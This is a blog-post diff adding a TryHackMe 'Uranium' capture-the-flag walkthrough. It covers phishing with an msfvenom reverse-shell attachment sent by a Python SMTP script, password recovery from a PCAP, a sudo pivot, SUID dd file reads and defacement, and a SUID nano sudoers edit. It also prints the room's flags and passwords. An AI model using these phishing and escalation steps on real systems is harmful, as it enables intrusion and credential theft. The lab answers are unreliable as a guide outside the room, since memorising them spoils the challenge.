@@ -1,0 +1,544 @@
+---
+slug: "thm-uranium"
+title: "Uranium - TryHackMe Writeup"
+date: "2026-12-27"
+platform: "TryHackMe"
+type: "Machine"
+category: "Social Engineering"
+os: "Linux"
+difficulty: "Hard"
+tags:
+  - "Phishing"
+  - "Email Attachment"
+  - "Cron Job"
+  - "Social Engineering"
+  - "PCAP Analysis"
+  - "SUID"
+  - "dd"
+  - "nano"
+  - "sudo"
+  - "Linux"
+excerpt: "A hard-rated TryHackMe room built entirely around phishing: an employee opens emailed attachments through a cron job, a chat binary leaks credentials from a recorded PCAP, an SUID dd crosses into the web user, and a root integrity-watcher accidentally mints a SUID nano that rewrites sudoers."
+retired: true
+rating: 4.6
+url: "https://asbawy.com/writeups/thm-uranium"
+description: "TryHackMe Uranium, step by step: phishing over SMTP, chat password from a PCAP, sudo into kral4, SUID dd for the web flag, and SUID nano to root."
+summary: "Send the application, read the chat, watch the watcher."
+art: "coin"
+paint: "green"
+steps:
+  - name: "Recon & OSINT"
+    text: "Three ports: SSH, a plain crypto landing page, and Postfix SMTP accepting unauthenticated mail for local users."
+    tools: "Nmap, curl, OSINT"
+  - name: "Phish"
+    text: "The employee's X posts reveal his inbox auto-runs attachments named application. An msfvenom ELF over SMTP lands a shell."
+    tools: "msfvenom, SMTP, nc"
+  - name: "Chat & Pivot"
+    text: "Recover the chat password from the first packet of a PCAP, get hakanbey's password from the kral4 bot, then sudo to kral4."
+    tools: "Python, sudo"
+  - name: "Web & Root"
+    text: "Use SUID dd as web to read web_flag.txt and deface index.html, triggering root's watcher to mint a SUID nano for sudoers."
+    tools: "dd, nano, sudo"
+---
+
+import { Callout } from "@/components/Callout";
+import { KillChain, SpoilerFlag } from "@/components/cyber/WriteupComponents";
+
+<KillChain
+  steps={[
+    {
+      phase: "Reconnaissance",
+      title: "Port Scanning & Web Enumeration",
+      desc: "Nmap exposed only three services: SSH (22), Postfix SMTP (25), and an Apache site titled 'Uranium Coin' on 80. Directory brute-forcing and vhost fuzzing on the web server returned nothing beyond the default template.",
+      tools: ["Nmap", "gobuster", "ffuf", "curl"],
+    },
+    {
+      phase: "Initial Access",
+      title: "Phishing Email With a Malicious Attachment",
+      desc: "The room description links the employee's Twitter profile. SMTP accepted mail for hakanbey@uranium.thm, and a per-minute cron job in hakanbey's crontab extracts attachments named 'application', chmods and executes them. An msfvenom ELF delivered over SMTP returned a reverse shell.",
+      tools: ["OSINT", "SMTP", "msfvenom", "nc"],
+    },
+    {
+      phase: "Enumeration",
+      title: "Chat Binary & PCAP Analysis",
+      desc: "The home directory held chat_with_kral4 (a Cython-compiled client) and /var/log/hakanbey_network_log.pcap recorded an old chat session. Parsing the TCP payloads revealed the chat password in the very first packet of the capture.",
+      tools: ["Python", "pcap parsing", "chat_with_kral4"],
+    },
+    {
+      phase: "Lateral Movement",
+      title: "Chat Social Engineering & sudo Pivot",
+      desc: "Chatting with the kral4 bot through the scripted conversation eventually made it leak hakanbey's own password. That password unlocked sudo -l, which allowed running /bin/bash as kral4 and reading user_2.txt.",
+      tools: ["chat_with_kral4", "sudo"],
+    },
+    {
+      phase: "Privilege Escalation (web)",
+      title: "SUID dd into the Web User",
+      desc: "As kral4, /bin/dd turned out to be SUID with owner web, so it executes as the web user and can read the 600-permission web_flag.txt straight out of the Apache document root.",
+      tools: ["GTFOBins", "dd"],
+    },
+    {
+      phase: "Root Compromise",
+      title: "Weaponising the Root Integrity Watcher",
+      desc: "Root runs htmlcheck.py, which monitors index.html. Planting a clean copy of nano in kral4's home, defacing the homepage with SUID dd, and waiting for the watcher to re-bless the binary produced a SUID-root nano that wrote hakanbey into /etc/sudoers - and sudo gave root.",
+      tools: ["cp", "dd", "nano", "sudo"],
+    },
+  ]}
+/>
+
+---
+
+## Introduction
+
+_Uranium_ is a hard-rated TryHackMe room that is, at its heart, a phishing exercise. The author says it plainly in the room description: "In this room, you will learn about one of the phishing attack methods. I tried to design a phishing room (cronjobs and services) as much as I could." Everything on the box exists to sell that idea - an SMTP server that accepts mail for the employees, a cron job that "opens" whatever they are sent, a chat service between colleagues, and a root-side integrity watcher that behaves exactly like an over-eager admin script.
+
+What makes the room hard is that none of the services are web-exploitable in the classic sense. The attack surface is people: their inbox, their chat history, and the automation running on their behalf.
+
+The room asks for six answers: the chat app password, hakanbey's password, and four flags (`user_1.txt`, `user_2.txt`, `web_flag.txt`, `root.txt`).
+
+---
+
+## Reconnaissance
+
+### Nmap Scan
+
+A full TCP port sweep comes back remarkably quiet - only three services are listening. Version detection against them:
+
+```bash
+nmap -sC -sV -Pn -p 22,25,80 10.112.165.207
+
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+25/tcp open  smtp    Postfix smtpd
+| ssl-cert: Subject: commonName=uranium
+| Subject Alternative Name: DNS:uranium
+|_smtp-commands: uranium, PIPELINING, SIZE 10240000, VRFY, ETRN, STARTTLS, ENHANCEDSTATUSCODES, 8BITMIME, DSN, SMTPUTF8
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+|_http-title: Uranium Coin
+Service Info: Host: uranium; OS: Linux
+```
+
+<Callout type="info">
+  Three services, one of them a mail server with **VRFY** advertised. Combined with the
+  room text pointing at an employee's Twitter account, the mail server is almost certainly
+  the intended entry point. The website itself is a stock HTML5 UP template ("Uranium Coin",
+  a crypto landing page) with nothing custom - directory brute-forcing with
+  `raft-small-directories` and vhost fuzzing with a 20k subdomain list both came back empty.
+</Callout>
+
+### OSINT - the Twitter profile
+
+The room text links a Twitter/X account for the employee **hakanbey** (the room explicitly warns not to attack the account - reading is fine, brute-forcing it is not). The profile bio confirms he works at **Uranium Coin**, and his posts give the two details the room expects you to pick up:
+
+1. **The email address** - combining his name (`hakanbey`) with the domain from his pinned post (`#uranium.thm`) gives `hakanbey@uranium.thm`.
+2. **The phishing hook** - his second post states outright that emailed attachments named `application` get opened and run in the terminal:
+
+> Everyone can send me application files (filename: "application") from my mail account. I open and review all applications one by one in the terminal.
+
+![hakanbey's X profile - the bio, the pinned post, and the "application files" tweet](/images/thm-uranium/xHk3wPrT.webp)
+
+### Confirming the mail path
+
+Before sending anything, it made sense to check which domains Postfix would accept and whether the recipient resolves:
+
+```text
+220 uranium ESMTP Postfix (Ubuntu)
+MAIL FROM:<applicant@ITCompany.com>     -> 250 2.1.0 Ok
+RCPT TO:<hakanbey@uranium.thm>          -> 250 2.1.5 Ok
+RCPT TO:<hakanbey@uranium.local>        -> 454 4.7.1 Relay access denied
+```
+
+`uranium.thm`, `uranium` and `localhost` are local domains; everything else is rejected as relay. The recipient is real.
+
+---
+
+## Initial Foothold - the Phishing Email
+
+### Crafting the attachment
+
+The Twitter hint says sent files get **opened and reviewed**. On Linux, "opening" an executable means running it, so the payload is a plain ELF reverse shell, delivered under the file name `application`:
+
+```bash
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<ATTACKER_VPN_IP> LPORT=9001 -f elf -o application
+```
+
+### Sending it over SMTP
+
+Python's `smtplib` builds the MIME message with the attachment named exactly `application`:
+
+```python
+import smtplib
+from email.message import EmailMessage
+
+msg = EmailMessage()
+msg["From"] = "applicant@ITCompany.com"
+msg["To"]   = "hakanbey@uranium.thm"
+msg["Subject"] = "Application"
+msg.set_content("Please find my application attached.")
+msg.add_attachment(open("application","rb").read(),
+                   maintype="application", subtype="octet-stream",
+                   filename="application")
+s = smtplib.SMTP("10.112.165.207", 25)
+s.ehlo("ITCompany.com"); s.send_message(msg); s.quit()
+```
+
+With `nc -lvnp 9001` waiting, the shell arrives within a minute:
+
+```text
+Connection from 10.112.165.207:45162
+id
+uid=1000(hakanbey) gid=1000(hakanbey) groups=1000(hakanbey)
+hostname
+uranium
+```
+
+### Why it worked - the cron job
+
+Reading hakanbey's crontab explains the whole mechanic:
+
+```text
+* * * * * ripmime -i /var/mail/hakanbey -d /home/hakanbey/mail_file/ ;
+find /home/hakanbey/mail_file/ -name "application*" -type f -exec chmod +x {} \; -exec {} \; ;
+> /var/mail/hakanbey ; rm /home/hakanbey/mail_file/*
+```
+
+Every minute, `ripmime` unpacks the mailbox into `~/mail_file/`, `find` matches anything named `application*`, `chmod +x` makes it executable, and `-exec {} \;` runs it. Then the mailbox is truncated and the evidence removed. The room even leaves the artefacts behind as a receipt:
+
+```text
+/home/hakanbey/mail_file/
+-rwx--x--x 1 hakanbey hakanbey 194 Dec 27 13:43 application
+```
+
+<Callout type="warning">
+  The filename is the exploit. The cron only executes files matching **`application*`**,
+  so a payload named anything else would sit in `mail_file/` unread. This is exactly how
+  real phishing works - the user's habits, not a software bug, decide what executes.
+</Callout>
+
+### user_1.txt
+
+```bash
+cat /home/hakanbey/user_1.txt
+```
+
+<SpoilerFlag label="user_1.txt" flag="thm{2aa50e58fa82244213d5438187c0da7c}" />
+
+---
+
+## The Chat App - Password Recovery
+
+### Finding the pieces
+
+The home directory holds one very interesting file:
+
+```text
+-rwxrwxr-x 1 hakanbey hakanbey 49376 Apr  9  2021 chat_with_kral4
+```
+
+`file` says it is a 64-bit ELF; `strings` shows Python/Cython symbols (`client.sendnreceive`, `PASSWORD :`, `127.0.0.1`, `__pyx_int_1234`). So it is a compiled Python client that connects to `127.0.0.1:1234` - the "chat app" from the first question.
+
+The second piece is sitting in `/var/log`:
+
+```text
+-rw-r--r-- 1 root root 1869 Apr 24  2021 hakanbey_network_log.pcap
+```
+
+### Parsing the PCAP
+
+tshark is not installed on the box, so the capture gets copied back and parsed with plain Python - the file is small and all payloads are TCP:
+
+```python
+import struct
+d = open("hakanbey_network_log.pcap","rb").read()
+off = 24
+while off < len(d):
+    _,_,incl,_ = struct.unpack("<IIII", d[off:off+16]); off += 16
+    pkt = d[off:off+incl]; off += incl
+    eth = pkt[14:]; ihl = (eth[0] & 0xf) * 4
+    if eth[9] == 6:
+        tcp = eth[ihl:]; pl = tcp[(tcp[12] >> 4) * 4:]
+        if pl: print(pl)
+```
+
+Every TCP payload in the capture:
+
+```text
+b'<CHAT_PASSWORD>\n'
+b'Hi Kral4\n'
+b'Hi bro\n'
+b'I forget my password, do you know my password ?\n'
+b"Yes, wait a sec I'll send you.\n"
+b'Oh , yes yes I remember. No need anymore. Ty..\n'
+b'Okay bro, take care !\n'
+```
+
+The conversation is a joke between two colleagues: one forgets a password, the other offers to send it, and then "remembers" - because **the very first packet of the session already carried it**, sent as the opening authentication line.
+
+<SpoilerFlag label="Chat app password" flag="MBMD1vdpjg3kGv6SsIz56VNG" />
+
+### Using the client
+
+Running the client and feeding it that string authenticates (a wrong one prints `NOT AUTHORIZED`):
+
+```text
+$ ./chat_with_kral4
+PASSWORD :<CHAT_PASSWORD>
+kral4:hi hakanbey
+->
+```
+
+<Callout type="warning">
+  The chat service is a one-shot systemd unit (`chatbot.service`, `Restart=always`,
+  `RestartSec=30`): it serves one session and exits. It also tracks state in
+  `/home/kral4/.check` - after failed or unexpected sessions mine stayed `False` and the
+  service cycled without ever binding port 1234. If that happens before you have `kral4`
+  access, restarting the machine clears it; once you are `kral4`, writing `True` back to
+  that file brings the listener straight back.
+</Callout>
+
+---
+
+## Pivoting to kral4 - the Conversation
+
+### Making the bot talk
+
+The bot replies to greetings and small talk. The sequence that matters:
+
+```text
+PASSWORD :<CHAT_PASSWORD>
+kral4:hi hakanbey
+->hi
+kral4:how are you?
+->fine and you
+kral4:what now? did you forgot your password again
+->yes
+kral4:okay your password is <HAKANBEY_PASSWORD> don't lose it PLEASE
+kral4:i have to go
+kral4 disconnected
+connection terminated
+```
+
+The same prank as the PCAP, played out live - kral4 just tells hakanbey his own password, which hakanbey apparently cannot remember.
+
+<SpoilerFlag label="hakanbey password" flag="Mys3cr3tp4sw0rD" />
+
+### sudo says hello
+
+```bash
+sudo -l
+# password: <HAKANBEY_PASSWORD>
+
+Matching Defaults entries for hakanbey on uranium:
+    env_reset, secure_path=...
+
+User hakanbey may run the following commands on uranium:
+    (kral4) /bin/bash
+```
+
+`sudo -u kral4 /bin/bash` drops a shell as the second user:
+
+```bash
+sudo -u kral4 /bin/bash -c 'cat /home/kral4/user_2.txt'
+```
+
+<SpoilerFlag label="user_2.txt" flag="thm{804d12e6d16189075db2d45449aeda5f}" />
+
+---
+
+## SUID dd - Reading the Web Flag
+
+### Enumeration as kral4
+
+Two things jump out in kral4's home and on the box:
+
+```text
+-rwsr-x--- 1 web kral4 76000 Apr 23  2021 /bin/dd
+```
+
+`dd` is **SUID with owner web**, and group kral4 - so kral4 may execute it, and it runs **as web**. Meanwhile the document root holds the prize:
+
+```text
+/var/www/html:
+-rw------- 1 web web     38 Apr 25  2021 web_flag.txt
+```
+
+`web_flag.txt` is mode 600, owned by web - unreadable by everyone else on the box, except by anything that executes as web.
+
+### GTFOBins to the rescue
+
+`dd if=FILE` reads any file the effective user can read:
+
+```bash
+/bin/dd if=/var/www/html/web_flag.txt
+```
+
+```text
+thm{REDACTED}
+0+1 records in
+0+1 records out
+38 bytes copied, 0.000742536 s, 51.2 kB/s
+```
+
+<SpoilerFlag label="web_flag.txt" flag="thm{019d332a6a223a98b955c160b3e6750a}" />
+
+<Callout type="info">
+  The `-rwsr-x--- web kral4` pair is the room's lateral step: owner **web**
+  (so it elevates to web), group **kral4** (so it is reachable from kral4). SUID `dd` also
+  writes - `echo data | dd of=FILE` - which is exactly what the next stage needs.
+</Callout>
+
+---
+
+## Root - Weaponising htmlcheck.py
+
+### The root-side service
+
+The process list shows a root-run watcher:
+
+```text
+root  769  /usr/bin/python3 /root/htmlcheck.py
+```
+
+and its unit file explains the restart behaviour:
+
+```text
+[Service]
+User=root
+ExecStart=/usr/bin/python3 /root/htmlcheck.py
+Restart=always
+RestartSec=30
+```
+
+### kral4's mail explains the game
+
+kral4's mailbox has a mail from root:
+
+```text
+From root@uranium.thm  Sat Apr 24 13:22:02 2021
+Subject: Hi Kral4
+
+I give SUID to the nano file in your home folder to fix the attack on our
+index.html. Keep the nano there, in case it happens again.
+```
+
+That mail is the design doc for the privesc. As `kral4`, `/root/htmlcheck.py` is not readable directly - the mail alone gives away the trigger. Inspecting the script afterward as `root` confirms the exact logic:
+
+```python
+import hashlib, os, time
+
+index_path = "/var/www/html/index.html"
+nano_path  = "/home/kral4/nano"
+
+index_hash = hashlib.md5(open(index_path, 'rb').read()).hexdigest()
+nano_hash  = hashlib.md5(open("/bin/nano", 'rb').read()).hexdigest()
+
+def check_integrity():
+    while True:
+        if hashlib.md5(open(index_path,'rb').read()).hexdigest() != index_hash:
+            if os.path.isfile(nano_path):
+                if hashlib.md5(open(nano_path,'rb').read()).hexdigest() != nano_hash:
+                    # not the real nano -> wall + shutdown now
+                    time.sleep(5); os.system('shutdown now')
+                else:
+                    time.sleep(5)
+                    os.system("sendEmail -t kral4@uranium.thm -f root@uranium.thm ... -m \"I think our index page has been hacked again. You know how to fix it, I am giving authorization.\"")
+                    time.sleep(10)
+                    os.system("chown root:root /home/kral4/nano && chmod 4777 /home/kral4/nano")
+                    break
+            else:
+                pass  # no nano planted yet -> nothing happens
+        time.sleep(5)
+
+check_integrity()
+```
+
+In words: if `index.html` changes **and** a copy of nano exists in kral4's home **and** its hash matches `/bin/nano`, root mails kral4 an "authorization" and then runs `chmod 4777` on that copy - minting a **SUID-root nano**.
+
+### Setting the stage
+
+As kral4 (via the sudo shell), plant the binary and trigger the watcher. The SUID `dd` writes the defacement as web:
+
+```bash
+cp /bin/nano /home/kral4/nano
+echo hacked | dd of=/var/www/html/index.html
+```
+
+```text
+0+1 records in
+0+1 records out
+7 bytes copied
+```
+
+About thirty seconds later root has mailed kral4 again:
+
+```text
+Subject: Hi Kral4
+I think our index page has been hacked again. You know how to fix it,
+I am giving authorization.
+```
+
+and the copy has been blessed:
+
+```text
+-rwsrwxrwx 1 root root 245872 Dec 27 14:20 /home/kral4/nano
+```
+
+### nano writes sudoers
+
+SUID nano opens any file as root. Editing `/etc/sudoers` needs a terminal, so the edit runs under a pty: open `/home/kral4/nano /etc/sudoers`, jump to end of buffer (`Alt+/`), append the rule, `Ctrl+O` + Enter to write, `Ctrl+X` to leave:
+
+```text
+[ Wrote 32 lines ]
+```
+
+```bash
+sudo tail -4 /etc/sudoers
+
+#includedir /etc/sudoers.d
+hakanbey ALL=(ALL:ALL) ALL
+```
+
+<Callout type="warning">
+  Editing `sudoers` directly skips `visudo`'s syntax check - a typo here can lock `sudo` out
+  entirely. A single, syntactically plain user rule appended at the end of the file is the
+  low-risk form; verify with `sudo -l` before relying on it.
+</Callout>
+
+### Root
+
+Exit the `kral4` shell to return to `hakanbey` (the user we just granted `sudo` to), then escalate to `root`:
+
+```bash
+exit        # back to hakanbey
+sudo -l     # (kral4) /bin/bash ... (ALL : ALL) ALL
+sudo id
+uid=0(root) gid=0(root) groups=0(root)
+sudo cat /root/root.txt
+```
+
+<SpoilerFlag label="root.txt" flag="thm{81498047439cc0426bafa1db5da699cd}" />
+
+---
+
+## Summary
+
+Uranium is a machine that never asks you to exploit a service - it asks you to exploit a person and the automation built around them:
+
+1. **OSINT + Phishing** - the room hands you the employee's identity; the crontab turns any emailed file named `application` into code execution.
+2. **Forensics as a password manager** - a leftover PCAP recorded the chat authentication, and the password was the first packet on the wire.
+3. **Social engineering a bot** - the scripted chat gives up hakanbey's real password in plain text, which unlocks the sudo pivot to kral4.
+4. **SUID cross-user pair** - `/bin/dd` owned by web with group kral4 reads the web flag and writes as web.
+5. **The watcher becomes the weapon** - root's integrity checker is honest to a fault: it "authorises" kral4 by making his nano copy SUID root, and SUID nano rewrites sudoers.
+
+The lesson underneath all of it: attachments, chats, and "fix it" emails are all trust boundaries. Here, every one of them was crossed by simply behaving like a colleague would.
+
+---
+
+## References
+
+- [GTFOBins - dd](https://gtfobins.github.io/gtfobins/dd/)
+- [GTFOBins - nano](https://gtfobins.github.io/gtfobins/nano/)
+- [HackTricks - Linux Privilege Escalation](https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html)
+- [Phishing with attachments - MITRE ATT&CK T1566.001](https://attack.mitre.org/techniques/T1566/001/)
+- [Scheduled Task/Job: Cron - MITRE ATT&CK T1053.003](https://attack.mitre.org/techniques/T1053/003/)
+- [Linux Privilege Escalation: Enumeration & Recon](/cheatsheet/linux/privesc-enumeration)
+- [Linux Privilege Escalation: Basics & Exploitation](/cheatsheet/linux/privesc-exploitation)
